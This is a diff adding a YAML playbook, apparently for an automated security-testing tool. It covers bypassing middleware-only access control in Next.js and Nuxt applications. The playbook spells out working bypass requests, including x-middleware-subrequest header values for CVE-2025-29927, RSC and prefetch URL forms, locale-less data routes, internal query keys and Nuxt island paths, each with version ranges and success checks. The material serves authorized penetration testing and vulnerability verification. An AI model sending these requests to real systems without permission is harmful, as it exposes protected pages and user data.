@@ -1,0 +1,160 @@
+schema_version: "1.1.0"
+id: framework-internal-middleware-bypass
+title: "Framework-internal requests skip middleware: Next.js x-middleware-subrequest, RSC/prefetch and data routes, Nuxt islands"
+summary: >
+  Meta-frameworks run auth in middleware (Next.js middleware.ts, Nuxt route middleware) but
+  also serve the same page through internal request forms: a sub-request header the
+  framework uses to stop middleware recursion, RSC and segment-prefetch URLs, locale-less
+  data routes, internal route-parameter query keys, and Nuxt's island renderer. When the
+  middleware matcher does not cover an internal form, or the framework trusts a header the
+  client can send, the page renders without the check. 2025-26 advisories: Next.js
+  CVE-2025-29927 (x-middleware-subrequest) and its 2026 matcher bypasses, and Nuxt
+  /__nuxt_island/page_*. The middleware must be the only gate: if the page or API checks
+  the session itself, these forms return nothing useful.
+category: web-appsec
+tags: [nextjs, nuxt, middleware, access-control, x-middleware-subrequest, rsc, i18n, component-islands]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies to a Next.js or Nuxt application (either fingerprint is enough) whose protected
+    pages are refused by middleware: a made-up path under the protected prefix is refused too
+    (401/403 or a redirect to login) instead of answering 404, because middleware runs before
+    routing.
+  required_signals:
+    - web.response.fingerprint.nextjs
+    - web.response.fingerprint.nuxt
+    - access_control.function_level.enforced_by_path_prefix
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: protected_page
+    type: string
+    description: A real page refused by middleware, e.g. /admin or /dashboard/settings.
+  - name: build_id
+    type: string
+    description: The Next.js build ID, from __NEXT_DATA__ ("buildId") or /_next/static/<buildId>/ asset paths.
+  - name: bypass_request
+    type: string
+    description: The internal request form that rendered the protected page.
+
+workflow_start: framework-and-gate
+steps:
+  - id: framework-and-gate
+    intent: >
+      Confirm the framework and that the gate is middleware. Next.js: X-Powered-By: Next.js,
+      /_next/static/ assets, a __NEXT_DATA__ script (Pages Router) or self.__next_f (App
+      Router). Nuxt: /_nuxt/ assets, __NUXT_DATA__ or window.__NUXT__. Then request a made-up
+      page under the protected prefix: middleware refuses it like the real page (401/403 or a
+      login redirect), while a made-up page elsewhere is 404. If both are 404, the check is in
+      the page itself, which this playbook does not bypass.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/   (framework fingerprint; links to protected pages)"
+      - "GET {{TARGET_URL}}/admin/no-such-page   expect: 401/403/307 to login = middleware"
+      - "GET {{TARGET_URL}}/no-such-route-404   expect: 404"
+    success_indicators:
+      - kind: http
+        status: 401
+        match: "a made-up page under the protected prefix is refused like the real one, on a Next.js or Nuxt app"
+        confidence: high
+    pivots:
+      on_success: [map-protected-routes]
+      on_failure: [done-negative]
+
+  - id: map-protected-routes
+    intent: >
+      List the real protected pages (links, sitemap, robots.txt, the client route manifest at
+      /_next/static/<buildId>/_buildManifest.js for Next.js) and note the build ID from
+      __NEXT_DATA__ or asset paths. Note whether the app uses the Pages Router (__NEXT_DATA__,
+      /_next/data/ requests) or the App Router (self.__next_f, RSC requests), and any locale
+      prefixes (/en/, /fr/).
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/_next/static/{{build_id}}/_buildManifest.js   (the page list)"
+    captures:
+      - name: protected_page
+        from: derived
+      - name: build_id
+        from: response.body
+    pivots:
+      on_completion: [internal-variants]
+
+  - id: internal-variants
+    intent: >
+      Request a CONFIRMED protected page through each internal form below that fits the
+      framework and version, one at a time, without following redirects. A 200 with the
+      page's content (or its JSON/RSC payload) is the bypass.
+    impact: noisy
+    consumes: [protected_page, build_id]
+    payloads:
+      - "Next.js 13.2 and later, root middleware: x-middleware-subrequest: middleware:middleware:middleware:middleware:middleware   (the name repeated up to the recursion limit of 5; with src/middleware.ts use src/middleware:src/middleware:src/middleware:src/middleware:src/middleware)   (CVE-2025-29927: 15.x < 15.2.3, 14.x < 14.2.25, 13.x < 13.5.9)"
+      - "Next.js 12.2 to 13.1: x-middleware-subrequest: middleware (or src/middleware); Next.js 12.0-12.1 (pages/_middleware.js): x-middleware-subrequest: pages/_middleware or pages/<dir>/_middleware   (CVE-2025-29927: 12.x < 12.3.5)"
+      - "App Router RSC and segment-prefetch forms: GET {{protected_page}} with RSC: 1 and Next-Router-Prefetch: 1, and the .rsc / segment-prefetch URL forms of the page   (CVE-2026-44575: 15.2.0 to < 15.5.16, 16.0.0 to < 16.2.5; CVE-2026-45109, the Turbopack follow-up: < 15.5.18, < 16.2.6; the advisories don't give the exact URL)"
+      - "Pages Router with i18n: GET /_next/data/{{build_id}}{{protected_page}}.json WITHOUT the locale prefix   (CVE-2026-44573: 12.2.0 to < 15.5.16, 16.0.0 to < 16.2.5; returns the page's SSR JSON)"
+      - "Dynamic routes: on an allowed path, add query keys that Next.js uses internally for route parameters so the page sees the protected value; Next.js prefixes those keys with nxtP (e.g. ?nxtPslug=<protected value>)   (CVE-2026-44574: 15.4.0 to < 15.5.16, 16.0.0 to < 16.2.5; the advisory doesn't name the key)"
+      - "App Router with Turbopack and a single entry in i18n.locales: try the page with and without the locale prefix   (CVE-2026-64642: 16.0.0 to < 16.2.11; no details published)"
+      - "Nuxt .server.vue pages with component islands (default in Nuxt 4): GET /__nuxt_island/page_<routeName>_<anyhash>, e.g. /__nuxt_island/page_admin_x   (CVE-2026-47200: nuxt 3.11.0 to 3.21.5, 4.0.0 to 4.4.5)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "the protected page's content, data JSON or rendered HTML, where the plain request is refused"
+        confidence: high
+        note: >
+          The x-middleware-subrequest forms are confirmed in labs/reference on Next.js 15.2.2:
+          only the five-times form passes; "middleware" alone is refused on 13.2 and later. A
+          CDN or proxy that strips the header (as Vercel does) blocks the first two forms.
+    captures:
+      - name: bypass_request
+        from: derived
+    pivots:
+      on_success: [verify]
+      on_failure: [done-negative]
+
+  - id: verify
+    intent: >
+      Confirm the bypass: the internal form returns the protected content and the plain
+      request still refuses it. Repeat once.
+    impact: read_only
+    consumes: [bypass_request]
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "protected content only through the internal form"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - a framework-internal request form rendered a page that middleware protects.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - the page or API checks the session itself, an edge strips the internal
+      header, the version is patched, or the framework is neither Next.js nor Nuxt.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/framework-internal-middleware-bypass.lab.mjs
+  date: "2026-12-08"
+  source: "https://github.com/advisories/GHSA-f82v-jwr5-mffw"
+
+references:
+  - "https://github.com/advisories/GHSA-f82v-jwr5-mffw (next, x-middleware-subrequest, CVE-2025-29927, 2025-03-21)"
+  - "https://github.com/advisories/GHSA-267c-6grr-h53f (next, segment-prefetch routes, CVE-2026-44575, 2026-05-11)"
+  - "https://github.com/advisories/GHSA-26hh-7cqf-hhc6 (next, segment-prefetch with Turbopack, CVE-2026-45109, 2026-05-11)"
+  - "https://github.com/advisories/GHSA-36qx-fr4f-26g5 (next, Pages Router i18n data routes, CVE-2026-44573, 2026-05-11)"
+  - "https://github.com/advisories/GHSA-492v-c6pp-mqqv (next, dynamic route parameter injection, CVE-2026-44574, 2026-05-11)"
+  - "https://github.com/advisories/GHSA-6gpp-xcg3-4w24 (next, Turbopack single locale, CVE-2026-64642, 2026-07-22)"
+  - "https://github.com/advisories/GHSA-hg3f-28rg-4jxj (nuxt, /__nuxt_island/page_*, CVE-2026-47200, 2026-05-29)"
+  - "CWE-285 (Improper Authorization), CWE-288, CWE-863"
